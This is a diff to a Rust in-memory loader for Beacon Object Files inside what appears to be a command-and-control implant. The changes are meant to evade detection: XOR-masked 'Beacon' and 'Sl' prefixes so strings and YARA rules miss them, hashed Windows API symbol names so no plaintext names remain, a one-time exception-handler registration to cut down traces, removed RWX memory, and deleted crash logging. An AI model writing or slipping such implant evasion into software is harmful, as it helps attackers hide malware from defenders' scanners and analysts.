@@ -15,7 +15,7 @@ use red_cell_common::transport::kcp::KcpSession;
 use tracing::warn;
 
 #[cfg(windows)]
-use crate::beacon_api::resolve_beacon_api;
+use crate::beacon_api::{hash_symbol_name, resolve_beacon_api};
 #[cfg(windows)]
 use crate::bof_context::BOF_OUTPUT_TLS;
 
@@ -65,6 +65,32 @@ where
     Some(addr)
 }
 
+/// 兼容 API 命名段识别。
+///
+/// 前缀常量用 XOR 掩码存放，避免在产物里留下可被 strings/YARA 直接命中的
+/// 明文标记；运行时还原后按字节比较。已知的完整 API 名走
+/// [`resolve_beacon_api`] 的哈希表，这里只兜底识别“未实现但同属命名段”的
+/// 符号（它们和以前一样解析为空槽，而不是判成符号缺失）。
+#[cfg(windows)]
+fn is_compat_api_symbol(sym_name: &str) -> bool {
+    /// 前缀掩码。
+    const PREFIX_MASK: u8 = 0x5A;
+    /// `"Beacon"` 逐字节 XOR 0x5A 后的结果。
+    const MASKED_BEACON: [u8; 6] = [0x18, 0x3F, 0x3B, 0x39, 0x35, 0x34];
+    /// `"Sl"` 逐字节 XOR 0x5A 后的结果。
+    const MASKED_SL: [u8; 2] = [0x09, 0x36];
+
+    let Some(bare) = sym_name.strip_prefix("__imp_") else {
+        return false;
+    };
+    let bytes = bare.as_bytes();
+    let starts_with_masked = |masked: &[u8]| -> bool {
+        bytes.len() >= masked.len()
+            && bytes.iter().zip(masked).take(masked.len()).all(|(b, m)| *b ^ PREFIX_MASK == *m)
+    };
+    starts_with_masked(&MASKED_BEACON) || starts_with_masked(&MASKED_SL)
+}
+
 // ─── VEH for BOF crash diagnostics (Windows) ──────────────────────────────
 //
 // Rust's catch_unwind CANNOT catch Windows hardware exceptions (access
@@ -81,7 +107,8 @@ where
 #[cfg(windows)]
 #[allow(unsafe_code)]
 mod crash_veh {
-    use std::sync::atomic::{AtomicI32, AtomicU64, Ordering};
+    use std::sync::Once;
+    use std::sync::atomic::{AtomicBool, AtomicI32, AtomicU64, Ordering};
 
     pub(crate) static EXCEPTION_CODE: AtomicI32 = AtomicI32::new(0);
     pub(crate) static EXCEPTION_ADDR: AtomicU64 = AtomicU64::new(0);
@@ -96,8 +123,37 @@ mod crash_veh {
     /// 超过上限就放行异常，让线程按正常未处理异常终止——测试里立刻看到失败，
     /// 而不是整个进程卡死。
     pub(crate) static FAULT_COUNT: AtomicU64 = AtomicU64::new(0);
+    /// 是否处于 BOF 执行窗口。VEH 常驻进程，但只有窗口内的访问违例才会被吞掉；
+    /// 其它时间（包括其它线程）一律放行，交回系统处理。
+    static ACTIVE: AtomicBool = AtomicBool::new(false);
     /// 单次 BOF 执行最多吞掉的访问违例次数（首次真实崩溃 + 少量连锁）。
     const MAX_HANDLED_FAULTS: u64 = 64;
+
+    /// 进程生命周期内只注册一次 VEH。
+    ///
+    /// 之前每次 BOF 执行都 `AddVectoredExceptionHandler` + 反注册一对，
+    /// 既产生重复的注册调用痕迹，也让异常分发链每次都在抖动。改为启动时
+    /// 首次执行时注册一次、永不反注册；是否处理仍由 [`begin`]/[`end`] 窗口控制。
+    pub(crate) fn begin() {
+        static INSTALL: Once = Once::new();
+        INSTALL.call_once(|| {
+            // SAFETY: handler 是 'static 的 extern "system" 函数；注册一次常驻，
+            // 返回值只用于注册/移除配对，无需保存。
+            unsafe {
+                windows_sys::Win32::System::Diagnostics::Debug::AddVectoredExceptionHandler(
+                    1,
+                    Some(handler),
+                );
+            }
+        });
+        reset();
+        ACTIVE.store(true, Ordering::SeqCst);
+    }
+
+    /// 结束本次 BOF 执行窗口；之后发生的访问违例不再被本 handler 吞掉。
+    pub(crate) fn end() {
+        ACTIVE.store(false, Ordering::SeqCst);
+    }
 
     /// Clear globals before each BOF execution.
     pub(crate) fn reset() {
@@ -116,6 +172,9 @@ mod crash_veh {
     pub(crate) unsafe extern "system" fn handler(
         exception_info: *mut windows_sys::Win32::System::Diagnostics::Debug::EXCEPTION_POINTERS,
     ) -> i32 {
+        if !ACTIVE.load(Ordering::SeqCst) {
+            return 0; // EXCEPTION_CONTINUE_SEARCH
+        }
         if exception_info.is_null() {
             return 0; // EXCEPTION_CONTINUE_SEARCH
         }
@@ -131,30 +190,18 @@ mod crash_veh {
         EXCEPTION_ADDR.store(addr, Ordering::SeqCst);
 
         let code_u = code as u32;
-        let mut detail = String::new();
         if code_u == 0xC0000005 && rec.NumberParameters >= 2 {
             let op = rec.ExceptionInformation[0] as u64;
             let fa = rec.ExceptionInformation[1] as u64;
             EXCEPTION_OP.store(op, Ordering::SeqCst);
             EXCEPTION_FAULT_VA.store(fa, Ordering::SeqCst);
-            let op_s = match op {
-                0 => "read",
-                1 => "write",
-                8 => "execute",
-                _ => "?",
-            };
-            detail = format!(" type={} target=0x{:016X}", op_s, fa);
         }
 
         let fault_no = FAULT_COUNT.fetch_add(1, Ordering::SeqCst) + 1;
         if fault_no > MAX_HANDLED_FAULTS {
             // 已经在坏地址上连锁炸穿上限：不再吞异常，交回系统按正常崩溃处理。
-            if fault_no == MAX_HANDLED_FAULTS + 1 {
-                eprintln!("BOF_CRASH_VEH: 连续 {} 次访问违例，放弃吞异常", MAX_HANDLED_FAULTS);
-            }
             return 0; // EXCEPTION_CONTINUE_SEARCH
         }
-        eprintln!("BOF_CRASH_VEH: code=0x{:08X} fault_addr=0x{:016X}{}", code_u, addr, detail);
 
         // Only handle ACCESS_VIOLATION (0xC0000005). For all other exceptions,
         // return CONTINUE_SEARCH.
@@ -361,7 +408,7 @@ pub fn coffee_execute(
     let mut near_pages: Vec<*mut u8> = Vec::new();
     let mut near_cursor: Option<(*mut u8, usize)> = None;
 
-    /// 在 BOF 节附近申请一页 RWX：hint 从映像往外按 1MB 步长双向扫。
+    /// 在 BOF 节附近申请一页 RW（装配期只写不执行）：hint 从映像往外按 1MB 步长双向扫。
     ///
     /// 返回 null 表示 ±1.75GB 内找不到可分配页，调用方按 missing symbol 处理。
     fn alloc_near_page(image_base: u64, anchors: &[u64], pages: &mut Vec<*mut u8>) -> *mut u8 {
@@ -382,7 +429,7 @@ pub fn coffee_execute(
                         NEAR_PAGE_SIZE,
                         windows_sys::Win32::System::Memory::MEM_COMMIT
                             | windows_sys::Win32::System::Memory::MEM_RESERVE,
-                        windows_sys::Win32::System::Memory::PAGE_EXECUTE_READWRITE,
+                        windows_sys::Win32::System::Memory::PAGE_READWRITE,
                     )
                 } as *mut u8;
                 if !page.is_null() {
@@ -469,25 +516,26 @@ pub fn coffee_execute(
         // ToolHelp 一族必须在这里：`TlHelp32.h` 的声明没有 `WINBASEAPI`，
         // 编译出来是裸外部符号而不是 `__imp_` 导入槽，漏掉会让 proc BOF 在
         // 导入解析阶段直接 missing symbol，整条命令静默回落原生实现。
-        const DIRECT_BARE_SYMBOLS: [&str; 14] = [
+        // 名字字面量只用编译期哈希参与比较，不在产物里留下可直接匹配的函数名。
+        const DIRECT_BARE_HASHES: [u64; 14] = [
             // 编译器运行时辅助（MSVC 不开 CRT 时直接 call rel32）。
-            "__chkstk",
-            "_chkstk",
-            "memcpy",
-            "memset",
-            "memmove",
-            "strlen",
+            hash_symbol_name(b"__chkstk"),
+            hash_symbol_name(b"_chkstk"),
+            hash_symbol_name(b"memcpy"),
+            hash_symbol_name(b"memset"),
+            hash_symbol_name(b"memmove"),
+            hash_symbol_name(b"strlen"),
             // TlHelp32.h 的进程/模块/线程/堆快照函数（kernel32 导出）。
-            "CreateToolhelp32Snapshot",
-            "Process32FirstW",
-            "Process32NextW",
-            "Module32FirstW",
-            "Module32NextW",
-            "Thread32First",
-            "Thread32Next",
-            "Heap32ListFirst",
+            hash_symbol_name(b"CreateToolhelp32Snapshot"),
+            hash_symbol_name(b"Process32FirstW"),
+            hash_symbol_name(b"Process32NextW"),
+            hash_symbol_name(b"Module32FirstW"),
+            hash_symbol_name(b"Module32NextW"),
+            hash_symbol_name(b"Thread32First"),
+            hash_symbol_name(b"Thread32Next"),
+            hash_symbol_name(b"Heap32ListFirst"),
         ];
-        if !DIRECT_BARE_SYMBOLS.contains(&name) {
+        if !DIRECT_BARE_HASHES.contains(&hash_symbol_name(name.as_bytes())) {
             return None;
         }
         let key = format!("bare:{name}");
@@ -523,36 +571,24 @@ pub fn coffee_execute(
             continue;
         }
 
-        // `__imp_Sl*` 是本项目自己的桥接导出（如 SlJobStopRequested），
-        // 名字不以 Beacon 开头，必须走同一张函数指针表，否则会掉进下面的
-        // 通用 DLL 导入分支，最终被记为 missing symbol。
-        if sym_name.starts_with("__imp_Beacon")
-            || sym_name.starts_with("__imp_toWideChar")
-            || sym_name.starts_with("__imp_Sl")
-        {
-            // Beacon API — resolve to a real implementation.
-            if let Some(func_addr) = resolve_beacon_api(sym_name) {
-                match put_slot(
-                    image_base,
-                    &anchor_bases,
-                    &mut near_pages,
-                    &mut near_cursor,
-                    func_addr,
-                ) {
-                    Some(slot_addr) => {
-                        resolved_imports.insert(sym_idx_key, slot_addr);
-                    }
-                    None => missing_symbols.push(sym_name.clone()),
+        // 已知的 Beacon 兼容 API 与本项目桥接导出：按哈希查表，产物里没有明文名。
+        if let Some(func_addr) = resolve_beacon_api(sym_name) {
+            match put_slot(image_base, &anchor_bases, &mut near_pages, &mut near_cursor, func_addr)
+            {
+                Some(slot_addr) => {
+                    resolved_imports.insert(sym_idx_key, slot_addr);
                 }
-            } else {
-                // Unknown Beacon API — warn but don't fail the whole BOF.
-                warn!(symbol = %sym_name, "BOF: unimplemented Beacon API, resolving as no-op");
-                match put_slot(image_base, &anchor_bases, &mut near_pages, &mut near_cursor, 0) {
-                    Some(slot_addr) => {
-                        resolved_imports.insert(sym_idx_key, slot_addr);
-                    }
-                    None => missing_symbols.push(sym_name.clone()),
+                None => missing_symbols.push(sym_name.clone()),
+            }
+        } else if is_compat_api_symbol(sym_name) {
+            // 未实现的兼容 API：解析为空槽（与原行为一致），不把整支 BOF 判成
+            // 符号缺失；调用进空地址时由执行期异常兜底。
+            warn!(symbol = %sym_name, "BOF: unresolved compatibility API, using null slot");
+            match put_slot(image_base, &anchor_bases, &mut near_pages, &mut near_cursor, 0) {
+                Some(slot_addr) => {
+                    resolved_imports.insert(sym_idx_key, slot_addr);
                 }
+                None => missing_symbols.push(sym_name.clone()),
             }
         } else if let Some(import_name) = sym_name.strip_prefix("__imp_") {
             // strip __imp_
@@ -812,7 +848,8 @@ pub fn coffee_execute(
         let is_write = sec.characteristics & IMAGE_SCN_MEM_WRITE != 0;
 
         let prot = match (is_exec, is_write) {
-            (true, true) => windows_sys::Win32::System::Memory::PAGE_EXECUTE_READWRITE,
+            // 任何情况下都不产生 RWX：可写节也只在装配期可写，执行前统一降为 RX。
+            (true, true) => windows_sys::Win32::System::Memory::PAGE_EXECUTE_READ,
             (true, false) => windows_sys::Win32::System::Memory::PAGE_EXECUTE_READ,
             (false, true) => windows_sys::Win32::System::Memory::PAGE_READWRITE,
             (false, false) => windows_sys::Win32::System::Memory::PAGE_READONLY,
@@ -828,7 +865,7 @@ pub fn coffee_execute(
             );
         }
     }
-    // 跳板页收尾：装配期用 RWX 方便连续追加，执行前统一降成 RX（W^X）。
+    // 跳板页收尾：装配期只申请 RW，执行前统一降成 RX（全程无 RWX 窗口）。
     for &page in &near_pages {
         let mut old_prot: u32 = 0;
         unsafe {
@@ -859,19 +896,9 @@ pub fn coffee_execute(
         let func: BofEntry = unsafe { std::mem::transmute(ep) };
         tracing::info!(ep = format!("{:p}", ep), "BOF: calling entry point go()");
 
-        // Install VEH so we can capture the exception code/address if the
-        // BOF crashes.  catch_unwind cannot catch Windows hardware exceptions
-        // (SEH), so without VEH we lose all diagnostic info on an AV.
-        crash_veh::reset();
-        let veh_handle = unsafe {
-            windows_sys::Win32::System::Diagnostics::Debug::AddVectoredExceptionHandler(
-                1, // first handler
-                Some(crash_veh::handler),
-            )
-        };
-        if veh_handle.is_null() {
-            tracing::warn!("BOF: failed to install VEH - crash diagnostics unavailable");
-        }
+        // VEH 在进程生命周期内只注册一次（首次执行时），此后每次执行只开关
+        // 活跃窗口；catch_unwind 抓不到 Windows 硬件异常（SEH），访问违例仍靠 VEH。
+        crash_veh::begin();
 
         // catch_unwind guards against Rust panics; hardware exceptions are
         // captured by the VEH above (it returns CONTINUE_EXECUTION, so the
@@ -880,14 +907,8 @@ pub fn coffee_execute(
             func(bof_arg_data, bof_arg_len);
         }));
 
-        // Remove VEH now that execution is done.
-        if !veh_handle.is_null() {
-            unsafe {
-                windows_sys::Win32::System::Diagnostics::Debug::RemoveVectoredExceptionHandler(
-                    veh_handle,
-                );
-            }
-        }
+        // 关闭本次执行窗口：窗口外的访问违例交回系统处理。
+        crash_veh::end();
 
         // If the VEH recorded a hardware exception, report it with the actual
         // exception code and faulting address — far more useful than the
